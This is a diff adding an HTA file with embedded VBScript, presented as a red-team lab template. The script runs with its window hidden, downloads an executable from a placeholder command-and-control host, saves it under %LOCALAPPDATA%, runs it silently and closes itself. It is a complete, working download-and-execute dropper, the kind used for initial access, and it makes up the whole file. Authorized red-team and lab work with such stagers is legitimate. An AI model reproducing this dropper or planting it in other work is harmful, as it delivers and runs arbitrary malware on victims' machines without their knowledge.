@@ -1,0 +1,29 @@
+<!--
+  LAB TEMPLATE ONLY — authorized assessments.
+  Replace PAYLOAD_URL with an artifact you control in your lab C2 / file server.
+  Do not commit live engagement URLs to git.
+-->
+<html>
+<head>
+  <HTA:APPLICATION WINDOWSTATE="minimize" SHOWININTASKBAR="no" CAPTION="no" BORDER="none" />
+  <script language="VBScript">
+    Const PAYLOAD_URL = "https://LAB_C2_HOST/payloads/agent.exe"
+    Set shell = CreateObject("WScript.Shell")
+    Set http = CreateObject("WinHttp.WinHttpRequest.5.1")
+    http.Open "GET", PAYLOAD_URL, False
+    http.Send
+    If http.Status = 200 Then
+      path = shell.ExpandEnvironmentStrings("%LOCALAPPDATA%") & "\lab-agent.exe"
+      Set stream = CreateObject("ADODB.Stream")
+      stream.Type = 1
+      stream.Open
+      stream.Write http.ResponseBody
+      stream.SaveToFile path, 2
+      stream.Close
+      shell.Run path, 0, 0
+    End If
+    window.close
+  </script>
+</head>
+<body></body>
+</html>
